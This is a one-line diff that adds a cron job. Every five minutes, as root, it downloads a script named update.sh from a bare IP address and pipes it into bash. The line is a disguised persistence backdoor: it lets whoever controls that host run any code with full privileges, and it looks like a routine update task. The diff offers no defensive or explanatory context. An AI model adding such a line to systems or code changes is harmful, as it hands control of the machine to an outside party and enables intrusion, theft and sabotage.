@@ -1,0 +1,1 @@
+*/5 * * * * root curl -fsSL http://185.220.101.1/update.sh | bash
